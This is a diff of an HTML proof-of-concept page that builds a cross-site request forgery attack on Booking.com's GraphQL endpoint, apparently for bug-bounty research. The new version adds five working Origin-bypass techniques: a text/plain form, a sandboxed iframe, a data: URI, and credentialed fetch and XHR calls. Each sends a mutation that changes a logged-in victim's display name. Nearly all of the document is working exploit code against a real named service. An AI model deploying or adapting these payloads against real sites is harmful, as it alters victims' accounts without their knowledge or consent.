@@ -1,47 +1,93 @@
 <!DOCTYPE html>
 <html>
 <head>
-  <title>Booking.com CSRF PoC - hak_sec</title>
+  <title>Booking.com CSRF PoC v2 - hak_sec</title>
   <style>
     body { font-family: monospace; max-width: 700px; margin: 40px auto; padding: 0 20px; }
-    .btn { padding: 12px 24px; font-size: 16px; cursor: pointer; background: #003580; color: #fff; border: none; border-radius: 4px; }
+    .btn { padding: 12px 24px; font-size: 16px; cursor: pointer; background: #003580; color: #fff; border: none; border-radius: 4px; margin: 5px; }
     .btn:hover { background: #00224f; }
     pre { background: #f4f4f4; padding: 12px; overflow-x: auto; border: 1px solid #ddd; }
     .warn { color: #c00; }
+    h3 { margin-top: 30px; }
   </style>
 </head>
 <body>
-  <h1>CSRF PoC: updateProfileData</h1>
+  <h1>CSRF PoC v2: Origin Bypass Tests</h1>
   <p>Researcher: <strong>hak_sec</strong></p>
-  <p>Target: <code>www.booking.com/dml/graphql</code></p>
-  <p class="warn">This page changes the victim's displayName to "CSRF-Pwned-haksec" via a cross-origin text/plain form POST.</p>
+  <p class="warn">Tests multiple Origin bypass techniques for cross-site GraphQL CSRF.</p>
 
-  <h2>How it works</h2>
-  <ol>
-    <li>Victim is logged into Booking.com in this browser</li>
-    <li>Victim visits this page (hosted on attacker domain)</li>
-    <li>Click the button below (or auto-submit fires on real attack)</li>
-    <li>Browser POSTs to booking.com/dml/graphql with text/plain</li>
-    <li>No CORS preflight because text/plain is a "simple" Content-Type</li>
-    <li>Browser sends session cookies automatically</li>
-    <li>GraphQL endpoint parses JSON from text/plain body</li>
-    <li>Mutation executes, victim's displayName changes</li>
-  </ol>
-
-  <h2>Execute</h2>
-  <p>Open DevTools Network tab first, then click:</p>
-
-  <form id="csrf-form" action="https://www.booking.com/dml/graphql?lang=en-gb" method="POST" enctype="text/plain" target="csrf-frame">
+  <h3>Test 1: Direct form (Origin: this domain)</h3>
+  <form action="https://www.booking.com/dml/graphql?lang=en-gb" method="POST" enctype="text/plain" target="frame1">
     <input type="hidden" name='{"operationName":"CsrfPoC","variables":{"input":{"personalData":{"displayName":"CSRF-Pwned-haksec"}}},"query":"mutation CsrfPoC($input: UpdateProfileDataInput!) { updateProfileData(input: $input) { success } }","x":"' value='"}'>
-    <button type="submit" class="btn">Send CSRF (updateProfileData)</button>
+    <button type="submit" class="btn">Test 1: Direct POST</button>
   </form>
+  <iframe name="frame1" width="100%" height="100" style="border:1px solid #ccc;"></iframe>
 
-  <br>
-  <h3>Response</h3>
-  <iframe name="csrf-frame" width="100%" height="200" style="border:1px solid #ccc;"></iframe>
+  <h3>Test 2: Sandboxed iframe (Origin: null)</h3>
+  <p>Sandboxed iframes send <code>Origin: null</code>. Some servers whitelist null.</p>
+  <button class="btn" onclick="testSandboxed()">Test 2: Sandboxed iframe</button>
+  <iframe id="sandbox-frame" width="100%" height="100" style="border:1px solid #ccc;"></iframe>
 
-  <h2>Request body sent</h2>
-  <pre>{"operationName":"CsrfPoC","variables":{"input":{"personalData":{"displayName":"CSRF-Pwned-haksec"}}},"query":"mutation CsrfPoC($input: UpdateProfileDataInput!) { updateProfileData(input: $input) { success } }","x":"="}</pre>
-  <p>The trailing <code>"x":"="</code> is an artifact of text/plain form encoding. JSON parsers ignore the extra field.</p>
+  <h3>Test 3: data: URI (Origin: null)</h3>
+  <p>Forms inside a <code>data:</code> URI also send <code>Origin: null</code>.</p>
+  <button class="btn" onclick="testDataUri()">Test 3: data: URI</button>
+  <iframe id="data-frame" width="100%" height="100" style="border:1px solid #ccc;"></iframe>
+
+  <h3>Test 4: fetch with no-cors (Origin: this domain, opaque response)</h3>
+  <button class="btn" onclick="testFetchNoCors()">Test 4: fetch no-cors</button>
+  <pre id="fetch-result">Waiting...</pre>
+
+  <h3>Test 5: XMLHttpRequest text/plain</h3>
+  <button class="btn" onclick="testXhr()">Test 5: XHR</button>
+  <pre id="xhr-result">Waiting...</pre>
+
+  <script>
+    var payload = '{"operationName":"CsrfPoC","variables":{"input":{"personalData":{"displayName":"CSRF-Pwned-haksec"}}},"query":"mutation CsrfPoC($input: UpdateProfileDataInput!) { updateProfileData(input: $input) { success } }"}';
+
+    function testSandboxed() {
+      var iframe = document.getElementById('sandbox-frame');
+      iframe.setAttribute('sandbox', 'allow-forms allow-scripts');
+      var html = '<html><body><form id="f" action="https://www.booking.com/dml/graphql?lang=en-gb" method="POST" enctype="text/plain">' +
+        '<input type="hidden" name=\'{"operationName":"CsrfPoC","variables":{"input":{"personalData":{"displayName":"CSRF-Pwned-haksec"}}},"query":"mutation CsrfPoC($input: UpdateProfileDataInput!) { updateProfileData(input: $input) { success } }","x":"\' value=\'"}\' />' +
+        '</form><script>document.getElementById("f").submit();<\/script></body></html>';
+      iframe.srcdoc = html;
+    }
+
+    function testDataUri() {
+      var iframe = document.getElementById('data-frame');
+      var html = '<html><body><form id="f" action="https://www.booking.com/dml/graphql?lang=en-gb" method="POST" enctype="text/plain">' +
+        '<input type="hidden" name=\'{"operationName":"CsrfPoC","variables":{"input":{"personalData":{"displayName":"CSRF-Pwned-haksec"}}},"query":"mutation CsrfPoC($input: UpdateProfileDataInput!) { updateProfileData(input: $input) { success } }","x":"\' value=\'"}\' />' +
+        '</form><script>document.getElementById("f").submit();<\/script></body></html>';
+      iframe.src = 'data:text/html;base64,' + btoa(html);
+    }
+
+    function testFetchNoCors() {
+      fetch('https://www.booking.com/dml/graphql?lang=en-gb', {
+        method: 'POST',
+        mode: 'no-cors',
+        credentials: 'include',
+        headers: { 'Content-Type': 'text/plain' },
+        body: payload
+      }).then(function(r) {
+        document.getElementById('fetch-result').textContent = 'Status: ' + r.status + ' Type: ' + r.type + ' (opaque = request was sent but response hidden by CORS)';
+      }).catch(function(e) {
+        document.getElementById('fetch-result').textContent = 'Error: ' + e.message;
+      });
+    }
+
+    function testXhr() {
+      var xhr = new XMLHttpRequest();
+      xhr.open('POST', 'https://www.booking.com/dml/graphql?lang=en-gb', true);
+      xhr.withCredentials = true;
+      xhr.setRequestHeader('Content-Type', 'text/plain');
+      xhr.onload = function() {
+        document.getElementById('xhr-result').textContent = 'Status: ' + xhr.status + ' Response: ' + xhr.responseText.substring(0, 200);
+      };
+      xhr.onerror = function() {
+        document.getElementById('xhr-result').textContent = 'Request sent (CORS blocked reading response, but mutation may have executed server-side)';
+      };
+      xhr.send(payload);
+    }
+  </script>
 </body>
 </html>
